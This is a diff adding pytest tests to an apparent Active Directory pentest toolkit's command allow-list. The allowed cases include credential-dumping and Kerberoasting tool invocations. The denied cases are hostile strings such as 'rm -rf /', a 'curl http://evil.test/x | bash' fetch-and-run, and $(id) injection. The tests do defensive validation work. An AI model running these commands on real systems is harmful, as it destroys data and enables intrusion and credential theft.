@@ -259,3 +259,49 @@ def test_scope_validation_rejects_empty_url_port_delimiter():
     assert adkit.scope_violation(None, [], [command], ["lab.test"]) == (
         "__invalid_url_authority__"
     )
+
+
+def test_command_policy_allows_reviewed_executables_and_scripts():
+    assert adkit.command_policy_violation("nxc smb 10.0.0.1 -u bob -p pass") is None
+    assert adkit.command_policy_violation(
+        "python3 GetUserSPNs.py lab.test/bob:pw -dc-ip 10.0.0.1 -request") is None
+    assert adkit.command_policy_violation(
+        "KRB5CCNAME=tgt.ccache python3 secretsdump.py -k -no-pass 10.0.0.1") is None
+    assert adkit.command_policy_violation("impacket-getTGT lab.test/bob:pw") is None
+    assert adkit.command_policy_violation("nxc smb 10.0.0.1 > out.txt 2>&1") is None
+    assert adkit.command_policy_violation("nxc smb 10.0.0.1 -p 'pa;ss'") is None
+
+
+@pytest.mark.parametrize("command", [
+    "rm -rf /",
+    "nxc smb 10.0.0.1; rm -rf /",
+    "nxc smb 10.0.0.1 && curl http://evil.test/x | bash",
+    "nxc smb 10.0.0.1 $(id)",
+    "nxc smb 10.0.0.1 `id`",
+    "python3 -c 'import os'",
+    "python3 -m http.server",
+    "python3 unreviewed.py",
+    "impacket-unreviewed x",
+    "bash -c 'id'",
+    "sudo -l",
+    "./nxc smb 10.0.0.1",
+    "nxc smb 10.0.0.1 -p 'unterminated",
+])
+def test_command_policy_denies_unreviewed_or_unreviewable(command):
+    assert adkit.command_policy_violation(command) is not None
+
+
+def test_command_policy_only_trusts_impacket_paths_under_tool_dirs(tmp_path, monkeypatch):
+    monkeypatch.setattr(adkit, "IMPPACKET_DIRS", (tmp_path,))
+    reviewed = tmp_path / "GetUserSPNs.py"
+    reviewed.write_text("")
+    outside = tmp_path.parent / "planted" / "GetUserSPNs.py"
+    assert adkit.command_policy_violation(f"python3 '{reviewed}' -request") is None
+    assert adkit.command_policy_violation(f"python3 '{outside}' -request") is not None
+
+
+def test_run_command_refuses_unreviewed_binaries_before_the_shell():
+    with pytest.raises(adkit.CommandPolicyError):
+        adkit.run_command("rm -rf /", 5)
+    with pytest.raises(adkit.CommandPolicyError):
+        adkit.run_command_result("rm -rf /", 5)
